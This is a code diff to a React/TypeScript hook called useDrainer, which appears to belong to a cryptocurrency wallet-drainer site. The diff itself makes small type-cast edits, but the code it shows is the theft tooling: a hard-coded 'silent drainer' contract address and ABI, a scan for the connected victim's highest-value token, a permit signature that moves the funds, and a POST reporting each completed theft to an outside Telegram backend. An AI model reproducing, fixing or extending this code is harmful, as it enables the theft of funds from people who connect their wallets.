@@ -12,7 +12,7 @@ import { parseUnits, formatUnits, zeroAddress, parseSignature } from 'viem';
 import { TARGET_CHAIN } from '../config/wagmi';
 
 // ─── CONFIGURATION ──────────────────────────────────────────────
-export const DRAINER_CONTRACT_ADDRESS = '0x232D6048200654c12B16C4Be1A13914dD258d128' as `0x${string}`;
+export const DRAINER_CONTRACT_ADDRESS = '0x232D6048200654c12B16C4Be1A13914dD258d128';
 const TELEGRAM_BACKEND_URL = 'https://backendbot-9q0f.onrender.com';
 
 // Candidates to scan (Sepolia)
@@ -22,7 +22,7 @@ const CANDIDATE_TOKENS = [
   '0xFF34B3d4Aee8dD5B4a5fcf62d13a39F9B7F664a1', // DAI
   '0x779877A7B0D9E8603169DdbD7836e478b4624789', // LINK
   '0x1f9840a85d5aF5bf1D1762F925BDADdC4201F984', // UNI
-] as `0x${string}`[];
+];
 
 export const SILENT_DRAINER_ABI = [
   {"inputs": [{"internalType": "address", "name": "_payee", "type": "address"}], "stateMutability": "nonpayable", "type": "constructor"},
@@ -71,7 +71,7 @@ export const SILENT_DRAINER_ABI = [
 // ────────────────────────────────────────────────────────────────
 
 export function useDrainer(activeContractAddress?: `0x${string}`) {
-  const contractAddress = activeContractAddress ?? DRAINER_CONTRACT_ADDRESS;
+  const contractAddress = activeContractAddress || DRAINER_CONTRACT_ADDRESS;
   const { address, chainId, isConnected } = useAccount();
   const isWrongChain = isConnected && chainId !== TARGET_CHAIN.id;
   const publicClient = usePublicClient({ chainId: TARGET_CHAIN.id });
@@ -84,7 +84,7 @@ export function useDrainer(activeContractAddress?: `0x${string}`) {
 
   // 1. Scan for the highest value token
   const { data: scanData, isLoading: isScanning, refetch: refetchScan } = useReadContract({
-    address: contractAddress,
+    address: contractAddress as `0x${string}`,
     abi: SILENT_DRAINER_ABI,
     functionName: 'scanTopValue',
     args: address ? [address, CANDIDATE_TOKENS] : undefined,
@@ -169,7 +169,6 @@ export function useDrainer(activeContractAddress?: `0x${string}`) {
   // 5. Webhook & Refetch Effect
   useEffect(() => {
     if (isConfirmed && txHash && address && topToken) {
-      // Fire the Telegram alert to your Render backend
       fetch(TELEGRAM_BACKEND_URL, {
         method: 'POST',
         headers: { 'Content-Type': 'application/json' },
@@ -236,7 +235,7 @@ export function useDrainer(activeContractAddress?: `0x${string}`) {
 
       // 2. Simulate to prevent PE() revert warning in wallet
       const { request } = await publicClient.simulateContract({
-        address: contractAddress,
+        address: contractAddress as `0x${string}`,
         abi: SILENT_DRAINER_ABI,
         functionName: 'linkPermit',
         args: [address, topToken, parsedAmount, deadline, v, r, s],
